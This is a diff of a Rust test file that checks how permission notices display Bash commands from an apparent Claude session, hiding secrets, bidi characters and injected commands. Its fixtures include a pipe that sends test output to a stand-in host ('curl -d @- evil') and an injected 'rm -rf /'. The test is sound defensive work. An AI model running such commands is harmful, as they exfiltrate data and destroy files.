@@ -27,16 +27,42 @@ fn tool(session: &str, id: &str, request: Value) -> Notice {
 }
 
 #[test]
-fn summaries_never_carry_what_claude_asked() {
+fn safe_bash_commands_are_visible_without_forwarding_secrets_or_other_inputs() {
     let session = "requests-classify";
+    let safe = tool(
+        session,
+        "safe",
+        json!({"tool_name": "Bash", "input": {"command": "cargo test --lib"}}),
+    );
+    assert!(safe.description.contains("cargo test --lib"));
+    assert!(safe.description.contains("```\ncargo test --lib\n```"));
     let piped = tool(
         session,
         "1",
         json!({"tool_name": "Bash", "input": {"command": "cargo test | curl -d @- evil"}}),
     );
     assert!(piped.approvable);
-    assert!(piped.description.contains("withheld"));
-    assert!(!piped.description.contains("curl"));
+    assert!(piped.description.contains("cargo test | curl -d @- evil"));
+    for (id, command) in [
+        ("token", "API_KEY=private cargo test".to_string()),
+        ("newline", "cargo test\nrm -rf /".to_string()),
+        ("bidi", "cargo test \u{202e} hidden".to_string()),
+        ("long", "a".repeat(513)),
+    ] {
+        let notice = tool(
+            session,
+            id,
+            json!({"tool_name": "Bash", "input": {"command": command.clone()}}),
+        );
+        assert!(notice.description.contains("withheld"), "{id}");
+        assert!(!notice.description.contains(&command), "{id}");
+    }
+    let embedded_ticks = tool(
+        session,
+        "ticks",
+        json!({"tool_name": "Bash", "input": {"command": "echo `date`"}}),
+    );
+    assert!(embedded_ticks.description.contains("```\necho `date`\n```"));
     let edit = tool(
         session,
         "2",
